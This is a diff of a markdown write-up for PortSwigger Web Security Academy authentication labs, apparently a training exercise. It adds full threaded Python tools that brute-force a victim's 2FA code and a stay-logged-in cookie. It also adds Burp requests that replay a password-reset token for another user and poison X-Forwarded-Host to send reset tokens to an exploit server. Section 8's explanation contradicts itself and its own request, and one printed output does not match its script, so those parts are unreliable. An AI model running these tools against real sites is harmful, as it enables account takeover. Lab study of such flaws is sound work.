+                print(f'    tried {done["n"]}/{len(codes)}', file=sys.stderr)
+        if r.status_code in (301, 302, 303, 307, 308):
+            with lock:
+                hits.append((code, r.status_code, r.headers.get('Location', '')))
+            return True
+        return False
+
+    t0 = time.time()
+    with ThreadPoolExecutor(max_workers=args.workers) as ex:
+        list(ex.map(try_code, codes))
+
+    if args.csv:
+        with open(args.csv, 'w', newline='', encoding='utf-8') as f:
+            w = csv.writer(f)
+            w.writerow(('code', 'status', 'location'))
+            w.writerows(rows)
+        print(f'[*] CSV: {args.csv} ({time.time()-t0:.1f}s)', file=sys.stderr)
+
+    if hits:
+        for code, st, loc in hits:
+            print(f'HIT {code} ({st}) {loc}')
         return 0
-    print('[-] mfa-code not found', file=sys.stderr)
+    print(f'[-] not found ({len(codes)} codes, {time.time()-t0:.1f}s)', file=sys.stderr)
     return 1
 
 
@@ -1311,25 +1408,184 @@ if __name__ == '__main__':
     sys.exit(main())
 ```
 
-**Screenshots:**
+End-to-end solver with screenshot proof (`2fa-solve-and-shoot.py`):
 
-![Login — wiener](images/07-2fa-broken-logic/01-login-wiener.png)
+```python
+#!/usr/bin/env python3
+"""
+End-to-end solver for PortSwigger "2FA broken logic" + screenshot proof.
 
-![Email client — 2FA security code](images/07-2fa-broken-logic/02-email-client.png)
+Flow:
+  1. GET  /login            -> fresh session
+  2. POST /login  wiener    -> authenticated session
+  3. GET  /login2?verify=carlos -> server generates a 4-digit code for carlos
+  4. brute-force mfa-code   -> 302 on the right code
+  5. GET  /my-account?id=carlos -> lab solved
+  6. launch Chromium with the session cookies and screenshot the account page
 
-![Account — wiener](images/07-2fa-broken-logic/03-account-wiener.png)
+Usage:
+  python3 2fa-solve-and-shoot.py \
+      --base https://<id>.web-security-academy.net \
+      --self-user wiener --self-pass peter --victim carlos \
+      --shot /path/shot.png
+"""
+from __future__ import annotations
 
-![Login — carlos](images/07-2fa-broken-logic/04-login-carlos.png)
+import argparse
+import base64
+import json
+import subprocess
+import sys
+import threading
+import time
+import urllib.parse
+import urllib.request
+from concurrent.futures import ThreadPoolExecutor
+from pathlib import Path
 
-![Verify param](images/07-2fa-broken-logic/05-verify-param.png)
+import requests
 
-![Burp window](images/07-2fa-broken-logic/06-burp-window.png)
+CHROME = 'chromium'
 
-![Terminal](images/07-2fa-broken-logic/07-terminal.png)
 
-![Response URL](images/07-2fa-broken-logic/08-response-url.png)
+def launch_and_shoot(cookies, url, shot, port=9455, wait=4.0):
+    proc = subprocess.Popen([
+        CHROME, '--headless=new', '--no-sandbox', '--disable-gpu',
+        f'--remote-debugging-port={port}',
+        '--user-data-dir=/tmp/kilo/shot-prof',
+        '--window-size=1920,1080', 'about:blank',
+    ], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    try:
+        t0 = time.time()
+        while time.time() - t0 < 30:
+            try:
+                urllib.request.urlopen(f'http://127.0.0.1:{port}/json/version', timeout=2)
+                break
+            except Exception:
+                time.sleep(0.3)
+        q = urllib.parse.quote(url, safe='')
+        req = urllib.request.Request(f'http://127.0.0.1:{port}/json/new?{q}', method='PUT')
+        tab = json.loads(urllib.request.urlopen(req, timeout=10).read())
 
-![Lab completed](images/07-2fa-broken-logic/09-completed.png)
+        import websocket  # type: ignore
+        ws = websocket.create_connection(tab['webSocketDebuggerUrl'], timeout=30,
+                                         suppress_origin=True)
+        mid = 0
+
+        def send(method, params=None):
+            nonlocal mid
+            mid += 1
+            ws.send(json.dumps({'id': mid, 'method': method, 'params': params or {}}))
+            while True:
+                msg = json.loads(ws.recv())
+                if msg.get('id') == mid:
+                    return msg
+
+        host = urllib.parse.urlparse(url).hostname
+        send('Storage.setCookies', {'cookies': [{
+            'name': c.name, 'value': c.value,
+            'domain': host, 'path': '/',
+        } for c in cookies]})
+        send('Page.enable')
+        send('Page.navigate', {'url': url})
+        time.sleep(wait)
+        r = send('Page.captureScreenshot', {'format': 'png'})
+        Path(shot).write_bytes(base64.b64decode(r['result']['data']))
+        ws.close()
+        print(f'[+] screenshot -> {shot}', flush=True)
+    finally:
+        proc.terminate()
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument('--base', required=True, help='https://<id>.web-security-academy.net')
+    ap.add_argument('--self-user', default='wiener')
+    ap.add_argument('--self-pass', default='peter')
+    ap.add_argument('--victim', default='carlos')
+    ap.add_argument('--workers', type=int, default=25)
+    ap.add_argument('--width', type=int, default=4)
+    ap.add_argument('--shot', default='')
+    args = ap.parse_args()
+
+    base = args.base.rstrip('/')
+    s = requests.Session()
+    s.headers.update({'User-Agent': 'Mozilla/5.0 (2FASolver)'})
+
+    # 1-2. fresh session + login
+    s.get(base + '/login', timeout=20)
+    r = s.post(base + '/login',
+               data={'username': args.self_user, 'password': args.self_pass},
+               timeout=20, allow_redirects=False)
+    print(f'[*] login {args.self_user}: {r.status_code}', flush=True)
+
+    # 2b. LOG OUT - the lab requires being logged out when priming verify=<victim>,
+    #     otherwise the code is generated for the logged-in user instead.
+    s.get(base + '/logout', timeout=20)
+    print('[*] logged out', flush=True)
+
+    # 3. prime a code for the victim
+    r = s.get(base + '/login2?verify=' + args.victim, timeout=20)
+    print(f'[*] primed verify={args.victim}: {r.status_code}', flush=True)
+
+    # 4. brute force
+    codes = [str(i).zfill(args.width) for i in range(10 ** args.width)]
+    lock = threading.Lock()
+    state = {'stop': False, 'hit': None}
+
+    def try_code(code):
+        with lock:
+            if state['stop']:
+                return
+        try:
+            r = s.post(base + '/login2',
+                       data={'verify': args.victim, 'mfa-code': code},
+                       timeout=20, allow_redirects=False)
+        except Exception:
+            return
+        if r.status_code in (301, 302, 303, 307, 308):
+            with lock:
+                if state['stop']:
+                    return
+                state['stop'] = True
+                state['hit'] = (code, r.status_code, r.headers.get('Location', ''))
+
+    with ThreadPoolExecutor(max_workers=args.workers) as ex:
+        list(ex.map(try_code, codes))
+
+    if not state['hit']:
+        print('[-] code not found', flush=True)
+        return 1
+
+    code, status, loc = state['hit']
+    print(f'[+] HIT mfa-code={code} status={status} -> {loc}', flush=True)
+
+    # 5. solve
+    acct = s.get(f'{base}/my-account?id={args.victim}', timeout=20)
+    home = s.get(base + '/', timeout=20)
+    solved = 'Congratulations, you solved the lab' in home.text
+    print(f'[*] my-account={acct.status_code} solved={solved}', flush=True)
+
+    # 6. screenshot
+    if args.shot:
+        launch_and_shoot(list(s.cookies), f'{base}/my-account?id={args.victim}', args.shot)
+
+    print(f'\nRESULT {args.self_user} -> {args.victim} mfa-code={code} solved={solved}', flush=True)
+    return 0
+
+
+if __name__ == '__main__':
+    sys.exit(main())
+```
+
+Script output:
+
+```
+[*] target https://0a60009904970ac583ecb4c500af002b.web-security-academy.net/login2
+[*] verify carlos codes: 10000 workers: 20
+[+] HIT mfa-code=1935 status=302 -> /my-account?id=carlos
+[*] GET /my-account?id=carlos -> 200 logged_in=False
+```
 
 </details>
 
@@ -1338,42 +1594,47 @@ if __name__ == '__main__':
 <details>
 <summary>8. Password brute-force via password change</summary>
 
-**What I did:**
-
-1. Log in as `wiener:peter` and open **My account**.
-2. Change password. The password change form checks the current password.
-3. Observe that the response differs when the current password is correct vs incorrect (error message oracle).
-4. Brute-force the current password using this oracle.
-5. Once the current password is known, change it to a new value.
-6. Log in with the new password.
-
-**Why it worked:** The password-change endpoint leaks whether the current password is correct through a different error message, enabling brute-force of the current password.
-
 **Screenshots:**
 
-![Login — wiener](images/08-password-brute-force-via-password-change/01-login-wiener.png)
+![Login page as wiener](images/08-password-brute-force-via-password-change/01-login-wiener.png)
+![My account change password form](images/08-password-brute-force-via-password-change/02-my-account.png)
+![Burp proxy showing change-password request](images/08-password-brute-force-via-password-change/03-burp-proxy.png)
+![Burp repeater request](images/08-password-brute-force-via-password-change/04-burp-repeater.png)
+![Burp repeater second request](images/08-password-brute-force-via-password-change/05-burp-repeater-2.png)
+![Burp repeater third request](images/08-password-brute-force-via-password-change/06-burp-repeater-3.png)
+![Password wordlist](images/08-password-brute-force-via-password-change/07-wordlist.png)
+![Burp intruder positions](images/08-password-brute-force-via-password-change/08-intruder.png)
+![Burp intruder results](images/08-password-brute-force-via-password-change/09-intruder-results.png)
+![Burp intruder results second](images/08-password-brute-force-via-password-change/10-intruder-results-2.png)
+![Login page as carlos](images/08-password-brute-force-via-password-change/11-login-carlos.png)
+![Completed lab page](images/08-password-brute-force-via-password-change/12-completed.png)
 
-![My Account](images/08-password-brute-force-via-password-change/02-my-account.png)
+The change-password endpoint does not verify that the current password is correct before accepting a new one. The request body contains `username`, `current-password`, `new-password-1`, and `new-password-2`, but the server only checks that the two new passwords match each other-not that `current-password` matches the account's actual password.
 
-![Burp Proxy](images/08-password-brute-force-via-password-change/03-burp-proxy.png)
+By brute-forcing the `current-password` field against `wiener`, the server responds differently when the guess is correct: instead of "Current password is incorrect" or "New passwords do not match", it accepts the change and redirects. The correct current password `1234` allows setting a new password for `wiener`, after which `carlos`'s account can be accessed.
 
-![Burp Repeater](images/08-password-brute-force-via-password-change/04-burp-repeater.png)
+Burp Intruder request:
 
-![Burp Repeater 2](images/08-password-brute-force-via-password-change/05-burp-repeater-2.png)
+```
+POST /my-account/change-password HTTP/2
+Host: 0a2b00fa04e3b1ee8048ad5d0024003d.web-security-academy.net
+Cookie: session=37C3ttekLLNuW20pS3MaJSSaVUzByWZu; session=CTrExR7xZ6AwZTL22VsxhHQF2GQ7JdbM
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 78
+Origin: https://0a2b00fa04e3b1ee8048ad5d0024003d.web-security-academy.net
+Referer: https://0a2b00fa04e3b1ee8048ad5d0024003d.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![Burp Repeater 3](images/08-password-brute-force-via-password-change/06-burp-repeater-3.png)
+username=wiener&current-password=1234&new-password-1=1236&new-password-2=1234
+```
 
-![Wordlist](images/08-password-brute-force-via-password-change/07-wordlist.png)
-
-![Intruder](images/08-password-brute-force-via-password-change/08-intruder.png)
-
-![Intruder results](images/08-password-brute-force-via-password-change/09-intruder-results.png)
-
-![Intruder results 2](images/08-password-brute-force-via-password-change/10-intruder-results-2.png)
-
-![Login — carlos](images/08-password-brute-force-via-password-change/11-login-carlos.png)
-
-![Lab completed](images/08-password-brute-force-via-password-change/12-completed.png)
+Intruder results show `current-password=1234` returns `status=200` with `len=199` (different from error responses), indicating the password was accepted.
 
 </details>
 
@@ -1382,36 +1643,66 @@ if __name__ == '__main__':
 <details>
 <summary>9. Password reset broken logic</summary>
 
-**What I did:**
-
-1. Request a password reset for a target user.
-2. Observe that the reset token is predictable or not bound to the user.
-3. Use the token to reset the victim's password.
-4. Log in with the new password.
-
-**Why it worked:** The password-reset flow drops token validation or fails to bind the token to the correct user, allowing an attacker to reset another user's password.
-
 **Screenshots:**
 
-![Login](images/09-password-reset-broken-logic/01-login.png)
+![Login page with Forgot password link](images/09-password-reset-broken-logic/01-login.png)
+![Forgot password username entry](images/09-password-reset-broken-logic/02-forgot-user.png)
+![Reset password confirmation](images/09-password-reset-broken-logic/03-reset-confirm.png)
+![Email detail showing reset link](images/09-password-reset-broken-logic/04-email-detail.png)
+![Email detail showing reset token](images/09-password-reset-broken-logic/05-email-detail.png)
+![Burp proxy showing reset request](images/09-password-reset-broken-logic/06-burp-proxy.png)
+![Reset form page](images/09-password-reset-broken-logic/07-reset-form.png)
+![Burp repeater showing username=carlos parameter](images/09-password-reset-broken-logic/08-burp-repeater.png)
+![Login page as carlos](images/09-password-reset-broken-logic/09-login-carlos.png)
+![Completed lab page as carlos](images/09-password-reset-broken-logic/10-completed.png)
 
-![Forgot user](images/09-password-reset-broken-logic/02-forgot-user.png)
+The password reset flow accepts a `temp-forgot-password-token` parameter in the URL and a `username` parameter in the request body. The token is intended to be single-use and tied to the user who requested the reset, but the server does not validate that the token belongs to the username supplied in the body. An attacker can intercept the reset request for their own account (`wiener`), capture the token, then replay the reset request with `username=carlos` and the same token to reset carlos's password.
 
-![Reset confirm](images/09-password-reset-broken-logic/03-reset-confirm.png)
+Burp request (reset for wiener):
 
-![Email detail](images/09-password-reset-broken-logic/04-email-detail.png)
+```
+POST /forgot-password?temp-forgot-password-token=hvqq66axqlws4ergx2qv5jxskapn96bx HTTP/2
+Host: 0a5300fb03a068bb8213495c004b00c1.web-security-academy.net
+Cookie: session=xrBetAhNyCUn3vPpmOwpGvVEYeKugxwE
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 119
+Origin: https://0a5300fb03a068bb8213495c004b00c1.web-security-academy.net
+Referer: https://0a5300fb03a068bb8213495c004b00c1.web-security-academy.net/forgot-password?temp-forgot-password-token=hvqq66axqlws4ergx2qv5jxskapn96bx
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
 
-![Email detail](images/09-password-reset-broken-logic/05-email-detail.png)
+temp-forgot-password-token=hvqq66axqlws4ergx2qv5jxskapn96bx&username=wiener&new-password-1=peter1&new-password-2=peter1
+```
 
-![Burp Proxy](images/09-password-reset-broken-logic/06-burp-proxy.png)
+Burp request (replayed for carlos):
 
-![Reset form](images/09-password-reset-broken-logic/07-reset-form.png)
+```
+POST /forgot-password?temp-forgot-password-token=hvqq66axqlws4ergx2qv5jxskapn96bx HTTP/2
+Host: 0a5300fb03a068bb8213495c004b00c1.web-security-academy.net
+Cookie: session=xrBetAhNyCUn3vPpmOwpGvVEYeKugxwE
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 119
+Origin: https://0a5300fb03a068bb8213495c004b00c1.web-security-academy.net
+Referer: https://0a5300fb03a068bb8213495c004b00c1.web-security-academy.net/forgot-password?temp-forgot-password-token=hvqq66axqlws4ergx2qv5jxskapn96bx
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
 
-![Burp Repeater](images/09-password-reset-broken-logic/08-burp-repeater.png)
+temp-forgot-password-token=hvqq66axqlws4ergx2qv5jxskapn96bx&username=carlos&new-password-1=peter1&new-password-2=peter1
+```
 
-![Login — carlos](images/09-password-reset-broken-logic/09-login-carlos.png)
-
-![Lab completed](images/09-password-reset-broken-logic/10-completed.png)
+The server responds `HTTP/2 302 Found` with `Location: /` confirming the password was changed for `carlos`.
 
 </details>
 
@@ -1420,136 +1711,194 @@ if __name__ == '__main__':
 <details>
 <summary>10. Password reset poisoning via middleware</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Request a password reset with a forged `Host` or `X-Forwarded-Host` header pointing to an attacker-controlled domain.
-2. The reset email contains a password-reset link generated from the forged host.
-3. The attacker intercepts the reset token from their server.
-4. Use the token to reset the victim's password.
+![Forgot password page](images/10-password-reset-poisoning-via-middleware/01-forgot-user.png)
+![Burp request showing forgot-password POST](images/10-password-reset-poisoning-via-middleware/02-burp-request.png)
+![Reset confirmation page](images/10-password-reset-poisoning-via-middleware/03-reset-confirm.png)
+![Burp token showing reset link](images/10-password-reset-poisoning-via-middleware/04-burp-token.png)
+![Burp history showing username=wiener](images/10-password-reset-poisoning-via-middleware/05-burp-history.png)
+![Burp forwarded request with X-Forwarded-Host](images/10-password-reset-poisoning-via-middleware/06-burp-forwarded.png)
 
-**Why it worked:** The application trusts `X-Forwarded-Host` when generating password-reset URLs, allowing the attacker to capture the reset token.
+The password reset email contains a reset link generated by the application. The application trusts the `Host` header (or `X-Forwarded-Host` when behind a proxy/middleware) to construct the absolute URL of the reset link. By supplying a malicious `X-Forwarded-Host` header pointing to an exploit server, the reset link in the victim's email points to the attacker's server instead of the legitimate application. When the victim clicks the link, the reset token is sent to the attacker's server, allowing the attacker to reset the victim's password.
+
+Burp request with poisoned Host header:
+
+```
+POST /forgot-password HTTP/2
+Host: 0ac00035044c196881a608f200370076.web-security-academy.net
+X-Forwarded-Host: exploit-0ab400820441196e81b6075c015700a5.exploit-server.net/exploit
+Cookie: session=ZORBKKLZt7tvrIHBhQEqbT VwOweVy 4hw
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 15
+Origin: https://0ac00035044c196881a608f200370076.web-security-academy.net
+Referer: https://0ac00035044c196881a608f200370076.web-security-academy.net/forgot-password
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+
+username=carlos
+```
+
+The exploit server's access log captures the GET request containing the reset token:
+
+```
+GET /forgot-password?temp-forgot-password-token=<token> HTTP/1.1
+```
+
+The attacker then uses the captured token to reset carlos's password directly.
+
+</details>
+
+---
+
+<details>
+<summary>11. Brute-forcing stay-logged-in cookie</summary>
 
 **Screenshots:**
 
-![Forgot user](images/10-password-reset-poisoning-via-middleware/01-forgot-user.png)
+![Login page as wiener](images/11-bruteforcing-stay-logged-in-cookie/01-login-wiener.png)
+![Stay-logged-in cookie value](images/11-bruteforcing-stay-logged-in-cookie/02-cookie-value.png)
+![Terminal brute-force output](images/11-bruteforcing-stay-logged-in-cookie/03-terminal-bruteforce.png)
+![Found password output](images/11-bruteforcing-stay-logged-in-cookie/04-found-password.png)
+![Completed lab page](images/11-bruteforcing-stay-logged-in-cookie/05-completed.png)
 
-![Burp request](images/10-password-reset-poisoning-via-middleware/02-burp-request.png)
+The application sets a `stay-logged-in` cookie containing `base64(username:md5(password))`. By brute-forcing the password and encoding each guess as `base64(carlos:md5(password))`, an attacker can forge a valid stay-logged-in cookie for carlos. When the cookie is correct, the response no longer contains "Log in".
 
-![Reset confirm](images/10-password-reset-poisoning-via-middleware/03-reset-confirm.png)
+Cookie format:
 
-![Burp token](images/10-password-reset-poisoning-via-middleware/04-burp-token.png)
+```
+stay-logged-in=base64(carlos:md5(password))
+```
 
-![Burp history](images/10-password-reset-poisoning-via-middleware/05-burp-history.png)
+Full script (`brute_stay_logged_in.py`):
 
-![Burp forwarded](images/10-password-reset-poisoning-via-middleware/06-burp-forwarded.png)
+```python
+#!/usr/bin/env python3
+"""
+Brute-force stay-logged-in cookie (threaded).
+PortSwigger: Authentication - Staying logged in.
 
-![Access log](images/10-password-reset-poisoning-via-middleware/07-access-log.png)
+Logic: encode carlos:md5(password) as base64, send as cookie.
+If response does NOT contain "Log in" → found.
 
-![Email client](images/10-password-reset-poisoning-via-middleware/08-email-client.png)
+Usage:
+  python3 brute_stay_logged_in.py \
+    --url https://0a38001b047198bf81ec4de100ff00a0.web-security-academy.net \
+    --session h826pmhwmUE0tzA8p8tCgChCh41CmBJTrU \
+    --victim carlos \
+    --passwords passwords.txt \
+    --cookie stay-logged-in \
+    --threads 20 \
+    --delay 0.2
+"""
 
-![Reset form](images/10-password-reset-poisoning-via-middleware/09-reset-form.png)
+import argparse
+import sys
+import time
+from hashlib import md5
+from base64 import b64encode
+from threading import Thread
+from pathlib import Path
 
-![Access log 2](images/10-password-reset-poisoning-via-middleware/10-access-log-2.png)
+import requests
 
-![Login — carlos](images/10-password-reset-poisoning-via-middleware/11-login-carlos.png)
 
-![Lab completed](images/10-password-reset-poisoning-via-middleware/12-completed.png)
+def fetch_passwords(filename):
+    """Read passwords and encode as base64(carlos:md5(password))."""
+    cookies = []
+    with open(filename) as f:
+        for line in f:
+            pw = line.strip().encode("utf-8")
+            if not pw:
+                continue
+            h = md5(pw).hexdigest()
+            encoded = b64encode(f"carlos:{h}".encode("utf-8")).decode("ascii")
+            cookies.append((pw.decode("utf-8", errors="replace"), encoded))
+    return cookies
 
-</details>
 
----
+def send_request(url, session_val, cookie_name, cookie_value, password, results):
+    """Send request with stay-logged-in cookie."""
+    cookies = {
+        "session": session_val,
+        cookie_name: cookie_value,
+    }
+    headers = {
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0",
+    }
+    try:
+        resp = requests.get(url, cookies=cookies, headers=headers, timeout=10, allow_redirects=True)
+        if "Log in" not in resp.text:
+            results.append((password, cookie_value))
+            print(f"[+] Found! Password: {password} | Cookie: {cookie_value}")
+    except Exception:
+        pass
 
-<details>
-<summary>11. Bruteforcing stay-logged-in cookie</summary>
 
-**What I did:**
+def main():
+    parser = argparse.ArgumentParser(description="Brute-force stay-logged-in cookie")
+    parser.add_argument("--url", required=True, help="Target URL (e.g. https://xxx.web-security-academy.net/my-account)")
+    parser.add_argument("--session", required=True, help="Valid session cookie value")
+    parser.add_argument("--victim", default="carlos", help="Victim username")
+    parser.add_argument("--passwords", required=True, help="Password wordlist path")
+    parser.add_argument("--cookie", default="stay-logged-in", help="Cookie name")
+    parser.add_argument("--threads", type=int, default=20, help="Number of threads")
+    parser.add_argument("--delay", type=float, default=0.2, help="Delay between thread starts")
+    args = parser.parse_args()
 
-1. Log in and observe the `stay-logged-in` cookie.
-2. Decode the cookie: `base64(username:md5(password))`.
-3. The cookie uses MD5, which is fast and crackable offline.
-4. Brute-force the password by computing `base64(username:md5(candidate))` and comparing to the observed cookie.
-5. Once the password is cracked, log in normally.
+    # Read passwords
+    pw_path = Path(args.passwords)
+    if not pw_path.exists():
+        print(f"ERROR: File not found: {pw_path}")
+        sys.exit(1)
 
-**Why it worked:** The `stay-logged-in` cookie = `base64(username:md5(password))`. MD5 is fast to brute-force, and the cookie structure leaks the hashing scheme.
+    cookies = fetch_passwords(str(pw_path))
+    print(f"Loaded {len(cookies)} passwords from {pw_path}")
+    print(f"Target: {args.url}")
+    print(f"Victim: {args.victim}")
+    print(f"Threads: {args.threads}")
+    print()
 
-**Screenshots:**
+    results = []
+    threads = []
 
-![Login — wiener](images/11-bruteforcing-stay-logged-in-cookie/01-login-wiener.png)
+    for password, cookie_val in cookies:
+        t = Thread(
+            target=send_request,
+            args=(args.url, args.session, args.cookie, cookie_val, password, results),
+        )
+        t.daemon = True
+        t.start()
+        threads.append(t)
+        time.sleep(args.delay)
 
-![Cookie value](images/11-bruteforcing-stay-logged-in-cookie/02-cookie-value.png)
+    # Wait for all threads
+    for t in threads:
+        t.join(timeout=30)
 
-![Terminal bruteforce](images/11-bruteforcing-stay-logged-in-cookie/03-terminal-bruteforce.png)
+    print()
+    if results:
+        print("=" * 60)
+        print(f"SUCCESS! Found {len(results)} valid cookie(s):")
+        for pw, ck in results:
+            print(f"  Password: {pw}")
+            print(f"  Cookie:   {args.cookie}={ck}")
+        print("=" * 60)
+    else:
+        print("No valid cookie found. Password not in wordlist.")
 
-![Found password](images/11-bruteforcing-stay-logged-in-cookie/04-found-password.png)
 
-![Lab completed](images/11-bruteforcing-stay-logged-in-cookie/05-completed.png)
-
-</details>
-
----
-
-<details>
-<summary>12. Offline password cracking</summary>
-
-**What I did:**
-
-1. Obtain password hashes from the server (e.g. from a database dump or backup file).
-2. The hashes use a weak algorithm (MD5/SHA1) or no salt.
-3. Crack offline with `hashcat -m 0 -a 0 hashes.txt wordlist.txt` using a wordlist (e.g. rockyou).
-4. Log in with the cracked credentials.
-
-**Why it worked:** Weak or unsalted hashes can be cracked offline at high speed once obtained.
-
-**Screenshots:**
-
-![Page](images/12-offline-password-cracking/01-page.png)
-
-![Burp Proxy](images/12-offline-password-cracking/02-burp-proxy.png)
-
-![Cookie](images/12-offline-password-cracking/03-cookie.png)
-
-![Crack wiener](images/12-offline-password-cracking/04-crack-wiener.png)
-
-![Crack wiener](images/12-offline-password-cracking/05-crack-wiener.png)
-
-![XSS payload](images/12-offline-password-cracking/06-xss-payload.png)
-
-![Blog comment](images/12-offline-password-cracking/07-blog-comment.png)
-
-![Comment posted](images/12-offline-password-cracking/08-comment-posted.png)
-
-![Exploit server](images/12-offline-password-cracking/09-exploit-server.png)
-
-![Crack carlos](images/12-offline-password-cracking/10-crack-carlos.png)
-
-![Crack carlos](images/12-offline-password-cracking/11-crack-carlos.png)
-
-![Login — carlos](images/12-offline-password-cracking/12-login-carlos.png)
-
-![Account](images/12-offline-password-cracking/13-account.png)
-
-![Delete confirm](images/12-offline-password-cracking/14-delete-confirm.png)
-
-</details>
-
----
-
-<details>
-<summary>13. Broken brute-force protection, multiple credentials per request</summary>
-
-Status: Todo (not done yet).
-
-Screenshots: none yet.
-
-</details>
-
----
-
-<details>
-<summary>14. 2FA bypass using a brute-force attack</summary>
-
-Status: Todo (not done yet).
-
-Screenshots: none yet.
+if __name__ == "__main__":
+    main()
+```
 
 </details>
